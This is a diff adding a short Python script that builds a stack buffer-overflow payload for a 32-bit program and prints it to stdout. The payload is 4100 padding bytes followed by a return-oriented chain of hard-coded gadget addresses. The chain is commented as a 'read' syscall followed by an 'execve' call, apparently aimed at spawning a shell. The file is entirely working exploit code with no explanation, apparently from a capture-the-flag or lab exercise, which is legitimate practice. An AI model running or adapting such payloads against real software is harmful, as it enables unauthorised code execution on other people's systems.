@@ -1,0 +1,25 @@
+import sys, time
+
+payload = b''
+payload += b'A' * 4100
+#read
+payload += b'\x1e\x90\x04\x08'
+payload += b'\x00\x00\x00\x00'
+payload += b'\x99\x90\x04\x08'
+payload += b'\x03\x00\x00\x00'
+payload += b'\x20\xc1\x04\x08'
+payload += b'\xf6\x90\x04\x08'
+payload += b'\x08\x00\x00\x00'
+payload += b'\xa7\x90\x04\x08'
+#execve
+payload += b'\x1e\x90\x04\x08'
+payload += b'\x20\xc1\x04\x08'
+payload += b'\x99\x90\x04\x08'
+payload += b'\x0b\x00\x00\x00'
+payload += b'\x00\x00\x00\x00'
+payload += b'\xf6\x90\x04\x08'
+payload += b'\x00\x00\x00\x00'
+payload += b'\xa7\x90\x04\x08'
+
+sys.stdout.buffer.write(payload)
+print() 
